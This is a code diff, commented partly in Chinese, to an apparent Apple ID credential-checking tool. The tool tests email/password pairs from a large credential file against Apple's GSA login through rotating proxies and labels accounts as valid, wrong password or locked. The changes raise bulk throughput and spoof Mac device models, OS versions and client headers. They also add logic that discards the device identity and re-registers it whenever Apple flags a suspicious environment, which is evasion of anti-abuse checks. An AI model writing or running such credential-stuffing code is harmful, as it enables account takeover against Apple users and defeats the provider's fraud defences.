@@ -37,7 +37,12 @@ from platform_runtime import atomic_json_replace
 
 SHUFFLE_SEED = 20261125
 DELAYED_RETRY_SECONDS = 3.0
-STREAM_READ_AHEAD_RECORDS = 10_000
+# The source is fully scanned and sparsely indexed before execution. Keep a
+# large bounded sequential-read window so a 2GB source can feed workers at
+# disk speed without duplicating the whole credential file in RAM.
+STREAM_READ_AHEAD_RECORDS = 262_144
+STREAM_MAX_QUEUED_RECORDS = 524_288
+STREAM_MAX_QUEUED_BYTES = 256 * 1024 * 1024
 SEGMENT_SAMPLE_CAP = 4096  # 每进程、每指标；长任务保持定长诊断内存
 DEBUG_FLAG = os.path.join(
     os.path.dirname(os.path.abspath(__file__)), 'data', 'debug.enabled')
@@ -63,6 +68,32 @@ def result_debug_enabled(path=None, now=None):
         enabled = os.path.isfile(target)
         cached.update(path=target, checked_at=clock, enabled=enabled)
         return enabled
+
+
+def request_device_metadata(identity):
+    """Display the actual GSA Client-Info header, never the current OS default."""
+    identity = identity if isinstance(identity, dict) else {}
+    info = identity.get('X-MMe-Client-Info') or identity.get('X-Mme-Client-Info')
+    if not isinstance(info, str):
+        return {}
+    match = re.match(r'^\s*<([^<>\r\n]{1,80})>\s*<([^<>\r\n]{1,120})>', info)
+    if not match:
+        return {}
+    model, system = match.groups()
+    parts = system.split(';')
+    result = {}
+    if re.fullmatch(r'[A-Za-z][A-Za-z0-9,._-]{0,63}', model):
+        result['device_model'] = model
+    if len(parts) >= 2 and re.fullmatch(r'\d{1,3}(?:\.\d{1,3}){0,3}', parts[1]):
+        result['device_os_version'] = parts[1]
+    return result
+
+
+def result_stage(result):
+    """Final GSA attempt only. Web retries never replace this stage."""
+    value = str((result or {}).get('stage') or '').strip().casefold()
+    return {'init': 'init', 'http_init': 'init',
+            'complete': 'complete', 'http_complete': 'complete', 'comp': 'complete'}.get(value, '')
 
 
 def compact_result_payload(row, debug=False):
@@ -91,6 +122,32 @@ def compact_result_payload(row, debug=False):
     else:
         reason = f'status={status}'
     compact['detail'] = reason
+    if value.get('gsa_au_state') in ('missing', 'null', 'non_string', 'blank', 'present', 'no_response'):
+        compact['gsa_au_state'] = value['gsa_au_state']
+        au = value.get('gsa_au')
+        compact['gsa_au'] = au[:128] if isinstance(au, str) else None
+    events = value.get('gsa_au_events')
+    if isinstance(events, list):
+        compact['gsa_au_events'] = [{key: event.get(key) for key in (
+            'stage', 'state', 'au', 'ec', 'hsc', 'http', 'spd_present')}
+            for event in events[-2:] if isinstance(event, dict)]
+    for key in ('spd_ut', 'spd_authmode'):
+        if type(value.get(key)) is int:
+            compact[key] = value[key]
+    for key in ('device_model', 'device_os_version'):
+        item = value.get(key)
+        if isinstance(item, str) and item and len(item) <= 64:
+            compact[key] = item
+    stage = result_stage(value)
+    if stage:
+        compact['stage'] = stage
+    for key in ('attempts', 'web_attempts'):
+        try:
+            count = int(value.get(key) or 0)
+        except (TypeError, ValueError, OverflowError):
+            continue
+        if count > (1 if key == 'attempts' else 0):
+            compact[key] = count
     return compact
 
 
@@ -720,8 +777,13 @@ def refine_repair_web_status(gsa_status, web, trace=None, *,
 RETRY_HTTP0 = 'http0'        # 连不上 → 换 IP
 RETRY_5XX = '5xx'            # 502/503/504 → 换 IP
 RETRY_ENV = 'env'            # -22421 设备环境异常 → 换 IP + 换公共头
+RETRY_DEVICE = 'device'      # 明确设备环境拒绝 → 删设备 + 换 IP + 重新注册
 RETRY_TIMEOUT = 'timeout'    # 超时 → 换 IP
 RETRY_NONE = None
+
+DEVICE_ENVIRONMENT_REASON = (
+    'this action could not be completed due to possible environment'
+)
 
 
 # Apple 对部分账号要求"必须用真 Mac 登录"，GSA 通道满足不了，不重试也不改判
@@ -729,49 +791,27 @@ EC_NEED_MAC = -23782
 
 # macOS Sonoma candidate profile. Only newly allocated identities use this profile.
 # Keep version/build/UA/model together; never rewrite a provisioned old identity.
-_OS = 'Mac OS X;14.4.1;23E224'
-_UA = 'akd/1.0 CFNetwork/1494.0.7 Darwin/23.4.0'
+_OS = 'Mac OS X;10.13.6;17G65'
+_UA = 'akd/1.0 CFNetwork/902.2 Darwin/17.7.0'
 _KIT = '<com.apple.AuthKit/1 (com.apple.akd/1.0)>'
-DEVICE_MODELS = ('MacBookPro15,1', 'MacBookPro16,1', 'Macmini9,1')
+DEVICE_MODELS = ('MacBookPro11,1', 'MacBookPro12,1', 'MacBookAir6,2', 'MacBookAir7,2')
 
 
 def device_profile(pool, slot):
-    """注册时随机挑型号并落盘，之后这台设备永远报同一个（同 cluster-lab 做法）。
-
-    随机是为了避免"槽位 1 永远是 MacBookPro11,1"这种规律；
-    落盘是为了同一台设备不会一会儿报 MacBook、一会儿报 iMac——那比型号单调更可疑。
-    """
-    try:
-        path = pool.slot_directory(slot) / 'device-profile.json'
-    except Exception:                                              # noqa: BLE001
-        path = None
-    if path is not None and path.exists():
-        try:
-            data = json.loads(path.read_text(encoding='utf-8'))
-            if isinstance(data, dict) and data.get('client_info') and data.get('user_agent'):
-                return data
-        except (OSError, ValueError):
-            pass
-    model = random.SystemRandom().choice(DEVICE_MODELS)
-    profile = {'model': model,
-               'client_info': f'<{model}> <{_OS}> {_KIT}',
-               'user_agent': _UA}
-    if path is not None:
-        try:
-            path.parent.mkdir(mode=0o700, parents=True, exist_ok=True)
-            fd = os.open(path, os.O_CREAT | os.O_EXCL | os.O_WRONLY, 0o600)
-            with os.fdopen(fd, 'w', encoding='utf-8') as handle:
-                handle.write(json.dumps(profile, ensure_ascii=False))
-        except (FileExistsError, OSError):
-            try:
-                return json.loads(path.read_text(encoding='utf-8'))
-            except (OSError, ValueError):
-                pass
-    return profile
+    """Template pool assigns once; registered identity pool reuses its pinned profile."""
+    from fastcheck.device_profiles import assign_device_profile
+    return assign_device_profile(pool, slot)
 
 
 def refine_status(result, bucket):
     """在 result_bucket 之上补一个明确的分类：-23782 = 需要真机。"""
+    from fastcheck.status import verified_spd_bucket, explicit_au_bucket
+    spd_bucket = verified_spd_bucket(result)
+    if spd_bucket is not None:
+        return spd_bucket
+    au_bucket = explicit_au_bucket(result)
+    if au_bucket is not None:
+        return au_bucket
     try:
         ec = int(result.get('apple_ec'))
     except (TypeError, ValueError):
@@ -787,6 +827,7 @@ def retry_kind(result, bucket):
     返回 (kind, summary)：
       RETRY_HTTP0 / RETRY_5XX / RETRY_TIMEOUT → 换 IP 再来
       RETRY_ENV                               → 换 IP 且换公共头
+      RETRY_DEVICE                            → 删除当前设备并重新注册
       RETRY_NONE                              → 结果明确，不重试
     """
     if bucket in ('wrong_password', 'locked', 'security_lock', 'not_active',
@@ -800,6 +841,13 @@ def retry_kind(result, bucket):
         ec = int(result.get('apple_ec'))
     except (TypeError, ValueError):
         ec = None
+    reason_values = (result.get('apple_message'), result.get('reason'),
+                     result.get('detail'))
+    normalized_reasons = (' '.join(str(value).split()).casefold()
+                          for value in reason_values if value)
+    if any(DEVICE_ENVIRONMENT_REASON in value
+           for value in normalized_reasons):
+        return RETRY_DEVICE, 'device_environment'
     if ec == -22421:
         return RETRY_ENV, f'ec={ec}'
     if http == 0:
@@ -1317,8 +1365,9 @@ def main():
     # 设备与公共头准备好之前不分配账号。共享队列仅在真正准备发业务
     # 请求时弹出一条，因此注册等待/失败不会污染任何账号结果。
     task_queue = DelayedRetryQueue(
-        iter(rows), ready_max=STREAM_READ_AHEAD_RECORDS, max_records=16384,
-        max_bytes=64 * 1024 * 1024)
+        iter(rows), ready_max=STREAM_READ_AHEAD_RECORDS,
+        max_records=STREAM_MAX_QUEUED_RECORDS,
+        max_bytes=STREAM_MAX_QUEUED_BYTES)
     active_workers = min(remaining_count, max(1, args.threads))
     missing_devices = max(0, active_workers - loaded_devices)
     print(f'账号进入共享待领队列 {remaining_count} 条；'
@@ -2005,12 +2054,8 @@ def main():
                         startup_runtime['public_header_ready'] += 1
                 startup_header_ready = True
                 first_public_header.set()
-            if profile and isinstance(raw, dict):
-                raw = dict(raw)
-                raw['X-MMe-Client-Info'] = profile['client_info']
-                raw['X-Mme-Client-Info'] = profile['client_info']
-                raw.setdefault('User-Agent', profile['user_agent'])
-            return raw
+            from fastcheck.device_profiles import apply_profile_headers
+            return apply_profile_headers(raw, profile)
 
         # ---- 3) 循环验证：每 per_ip 条换 IP，每 otp_reuse 条换公共头 ----
         with lock:
@@ -2035,6 +2080,21 @@ def main():
                         0, device_inventory['ready'] - 1)
                     device_pool_cv.notify_all()
                 device_exhausted = True
+
+        def retire_current_device():
+            """Delete the current registered identity after an explicit environment refusal."""
+            nonlocal device_exhausted
+            if pool.consume_worker_slot(slot, 1):
+                device_headers.invalidate(slot)
+                with lock:
+                    results['device_retired'] += 1
+                    results['device_ready'].discard(slot)
+                    results['device_in_use'].discard(slot)
+                with device_pool_cv:
+                    device_inventory['ready'] = max(
+                        0, device_inventory['ready'] - 1)
+                    device_pool_cv.notify_all()
+            device_exhausted = True
 
         while not stop.is_set():
             ready_wait = task_queue.ready_wait()
@@ -2233,9 +2293,12 @@ def main():
                         result = gs.check(email, password, proxy,
                                           timeout=per_hop,
                                           retries=0, identity=identity)
+                        result.update(request_device_metadata(identity))
                         attempt_ms.append(round((time.perf_counter() - _a0) * 1000, 1))
                         probe_status = refine_status(result, result_bucket(result))
                         kind, why = retry_kind(result, probe_status)
+                        if kind == RETRY_DEVICE:
+                            retire_current_device()
                         if kind is not None:
                             proxy_failed = True
                         chk_ms = (time.perf_counter() - t_chk) * 1000
@@ -2243,7 +2306,7 @@ def main():
                         if (kind is not None and attempts <= args.retry
                                 and not stop.is_set()):
                             retry_reason = why
-                            if kind == RETRY_ENV:
+                            if kind in (RETRY_ENV, RETRY_DEVICE):
                                 device_headers.invalidate(slot)
                             proxy_failed = True
                             context = {
@@ -2439,6 +2502,9 @@ def main():
                        **device_meta,
                        'device_limit': max(0, int(args.device_max_uses or 0)),
                        'raw_status': raw_status,
+                       'stage': result_stage(result),
+                       'device_model': result.get('device_model'),
+                       'device_os_version': result.get('device_os_version'),
                        'proxy': _proxy_host(proxy),
                        'status': final_status, 'gsa_status': status,
                        'final': final_status,
@@ -2450,6 +2516,11 @@ def main():
                        'spd_rule': result.get('spd_rule'),
                        'account_two_factor_status': result.get('account_two_factor_status'),
                        'gsa_auth_type': result.get('auth_type'),
+                       'gsa_au': result.get('gsa_au'),
+                       'gsa_au_state': result.get('gsa_au_state'),
+                       'gsa_au_events': result.get('gsa_au_events'),
+                       'spd_ut': (result.get('spd_facts') or {}).get('ut'),
+                       'spd_authmode': (result.get('spd_facts') or {}).get('authmode'),
                        'detail': str(result.get('apple_message')
                                      or result.get('detail') or '')[:160],
                        'http': result.get('http'), 'ms': round(elapsed, 1),
